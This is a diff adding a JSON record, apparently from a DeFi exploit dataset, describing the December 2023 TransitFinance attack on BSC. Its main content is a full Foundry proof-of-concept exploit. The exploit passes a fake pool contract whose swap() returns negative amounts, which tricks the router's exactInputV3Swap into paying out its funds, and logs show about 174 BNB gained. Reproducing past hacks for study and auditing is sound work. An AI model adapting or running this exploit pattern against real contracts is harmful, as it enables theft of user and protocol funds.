@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20231220_transitfinance",
+  "slug": "transitfinance_lackofvalidatio",
+  "vuln_type": "Lack of Validation Pool",
+  "protocol_name": "TransitFinance",
+  "attack_date": "2023-12-20",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "TransitFinance - Lack of Validation Pool - Lost: ~110k - Lost: ~110k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n/*\n    Attack tx: https://explorer.phalcon.xyz/tx/bsc/0x93ae5f0a121d5e1aadae052c36bc5ecf2d406d35222f4c6a5d63fef1d6de1081\n    Tweet alert: https://twitter.com/Phalcon_xyz/status/1737355152779030570\n\n    [PASS] testExploit() (gas: 226246)\n    Logs:\n        Balance BNB before attack: 0.000000000000000001\n        Balance USD of router: 43841.867959016089190183\n        Balance BNB after attack: 173.907186477338745776\n*/\n\nstruct ExactInputV3SwapParams {\n    address srcToken;\n    address dstToken;\n    address dstReceiver;\n    address wrappedToken;\n    uint256 amount;\n    uint256 minReturnAmount;\n    uint256 fee;\n    uint256 deadline;\n    uint256[] pools;\n    bytes signature;\n    string channel;\n}\n\ncontract ContractTest is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    address router = 0x00000047bB99ea4D791bb749D970DE71EE0b1A34;\n\n    address pool_usd_wbnb = 0x36696169C63e42cd08ce11f5deeBbCeBae652050;\n\n    address usd = 0x55d398326f99059fF775485246999027B3197955;\n\n    address wbnb = 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c;\n\n    address bnb = address(0);\n\n    function setUp() external {\n        cheats.createSelectFork(\"bsc\", 34_506_417 - 1);\n        deal(address(this), 1);\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"Balance BNB before attack\", address(this).balance, 18);\n        emit log_named_decimal_uint(\"Balance USD of router\", IERC20(usd).balanceOf(router), 18);\n        uint256[] memory pools = new uint256[](2);\n        pools[0] = uint256(uint160(address(this)));\n        pools[1] = 452_312_848_583_266_388_373_324_160_500_822_705_807_063_255_235_247_521_466_952_638_073_588_228_176;\n        ExactInputV3SwapParams memory params = ExactInputV3SwapParams({\n            srcToken: bnb,\n            dstToken: bnb,\n            dstReceiver: address(this),\n            wrappedToken: wbnb,\n            amount: 1,\n            minReturnAmount: 0,\n            fee: 0,\n            deadline: block.timestamp,\n            pools: pools,\n            signature: bytes(\"\"),\n            channel: \"\"\n        });\n        ITransitRouter(router).exactInputV3Swap{value: 1}(params);\n        emit log_named_decimal_uint(\"Balance BNB after attack\", address(this).balance, 18);\n    }\n\n    function token0() external view returns (address) {\n        return wbnb;\n    }\n\n    function token1() external view returns (address) {\n        return usd;\n    }\n\n    function fee() external pure returns (uint24) {\n        return 0;\n    }\n\n    function swap(\n        address recipient,\n        bool zeroForOne,\n        int256 amountSpecified,\n        uint160 sqrtPriceLimitX96,\n        bytes calldata data\n    ) external returns (int256 amount0, int256 amount1) {\n        return (-int256(IERC20(usd).balanceOf(router)), -int256(IERC20(usd).balanceOf(router)));\n    }\n\n    receive() external payable {}\n}\n\ninterface ITransitRouter {\n    function transitFee() external view returns (uint256, uint256);\n    function exactInputV3Swap(\n        ExactInputV3SwapParams calldata params\n    ) external payable returns (uint256 returnAmount);\n}\n\ninterface IUniswapV3Pool {\n    function token0() external view returns (address);\n    function token1() external view returns (address);\n    function fee() external view returns (uint24);\n    function swap(\n        address recipient,\n        bool zeroForOne,\n        int256 amountSpecified,\n        uint160 sqrtPriceLimitX96,\n        bytes calldata data\n    ) external returns (int256 amount0, int256 amount1);\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-12/TransitFinance_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~110k"
+  }
+}
